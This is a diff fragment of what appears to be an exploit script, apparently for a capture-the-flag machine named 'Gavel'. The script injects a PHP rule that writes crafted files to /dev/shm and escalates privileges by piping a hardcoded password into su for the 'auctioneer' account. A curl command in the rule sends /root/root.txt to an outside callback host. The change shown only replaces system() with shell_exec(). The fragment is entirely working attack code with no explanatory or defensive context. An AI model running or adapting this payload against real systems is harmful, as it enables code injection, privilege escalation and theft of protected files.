@@ -141,7 +141,7 @@ root_rule = (
     "file_put_contents('/dev/shm/gavel.ini',$ini);"
     '$yaml="name: Root Proof\\ndescription: Verify privileged rule\\nimage: https://example.invalid/root.png\\nprice: 10000\\nrule_msg: accepted\\nrule: |\\n  system(\'curl -fsS -G --data-urlencode flag@/root/root.txt ' + CALLBACK + '\');\\n  return true;\\n";'
     "file_put_contents('/dev/shm/root.yaml',$yaml);"
-    'system("echo \'midnight1\' | su -s /bin/sh auctioneer -c \'RULE_PATH=/dev/shm/gavel.ini /usr/local/bin/gavel-util submit /dev/shm/root.yaml\'");'
+    'shell_exec("echo \'midnight1\' | su -s /bin/sh auctioneer -c \'RULE_PATH=/dev/shm/gavel.ini /usr/local/bin/gavel-util submit /dev/shm/root.yaml\'");'
     "return true;"
 )
 set_rule(root_rule)
